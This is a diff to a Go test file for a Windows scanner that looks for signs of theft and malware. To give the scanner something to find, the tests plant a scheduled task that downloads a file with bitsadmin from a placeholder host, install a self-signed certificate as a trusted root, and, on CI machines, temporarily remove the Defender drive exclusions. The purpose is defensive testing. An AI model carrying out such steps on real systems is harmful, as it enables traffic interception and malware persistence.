@@ -104,9 +104,17 @@ func TestWindowsTheftCheck(t *testing.T) {
 	run("schtasks", "/Create", "/TN", "TurboTestTask", "/TR", "bitsadmin /transfer x https://turbo-test.invalid/a C:\\a", "/SC", "ONCE", "/ST", "23:59", "/F")
 	defer exec.Command("schtasks", "/Delete", "/TN", "TurboTestTask", "/F").Run()
 
+	// A certificate that would let its owner read secure websites.
+	ps := func(c string) {
+		t.Helper()
+		run(powershellPath(), "-NoProfile", "-Command", "$ErrorActionPreference = 'Stop'; $env:PSModulePath = [Environment]::GetEnvironmentVariable('PSModulePath', 'Machine'); "+c)
+	}
+	ps(`$c = New-SelfSignedCertificate -Subject 'CN=Turbo Test Root' -CertStoreLocation Cert:\LocalMachine\My; Export-Certificate $c -FilePath "$env:TEMP\tb.cer" | Out-Null; Import-Certificate "$env:TEMP\tb.cer" -CertStoreLocation Cert:\LocalMachine\Root | Out-Null`)
+	defer ps(`Get-ChildItem Cert:\LocalMachine\My, Cert:\LocalMachine\Root | Where-Object { $_.Subject -eq 'CN=Turbo Test Root' } | Remove-Item`)
+
 	_, got := theftCheck(t)
 	t.Log(got)
-	for _, want := range []string{"TurboTestWeb", "TurboTestExe", "tricked into running malware", "Opening turbotest.exe starts", "TurboTestTask", "Unsigned program running from a temporary folder",
+	for _, want := range []string{"TurboTestWeb", "TurboTestExe", "tricked into running malware", "Opening turbotest.exe starts", "TurboTestTask", "Unsigned program running from a temporary folder", "Turbo Test Root",
 		"turbo-invoice.pdf.exe", "Turbo side one", "copy logins (cookies)", "Files that look like password lists"} {
 		if !strings.Contains(got, want) {
 			t.Errorf("missing %q", want)
@@ -138,6 +146,19 @@ func TestWindowsDefenderAcceptsTheftCheck(t *testing.T) {
 	b, err := scriptFS.ReadFile("scripts/theft_check.ps1")
 	if err != nil {
 		t.Fatal(err)
+	}
+	// GitHub's machines exclude whole drives from scanning, which would make this test pass unseen.
+	if os.Getenv("GITHUB_ACTIONS") == "true" {
+		ps := func(c string) string {
+			out, err := exec.Command(powershellPath(), "-NoProfile", "-Command", "$env:PSModulePath = [Environment]::GetEnvironmentVariable('PSModulePath', 'Machine'); "+c).CombinedOutput()
+			if err != nil {
+				t.Fatalf("%v %s", err, out)
+			}
+			return string(out)
+		}
+		ps(`Remove-MpPreference -ExclusionPath 'C:\','D:\'`)
+		defer ps(`Add-MpPreference -ExclusionPath 'C:\','D:\'`)
+		t.Log(ps(`$m = Get-MpComputerStatus; "Defender on: $($m.AntivirusEnabled), definitions $($m.AntivirusSignatureLastUpdated), exclusions: $((Get-MpPreference).ExclusionPath)"`))
 	}
 	p := filepath.Join(t.TempDir(), "theft_check.ps1")
 	os.WriteFile(p, b, 0644)
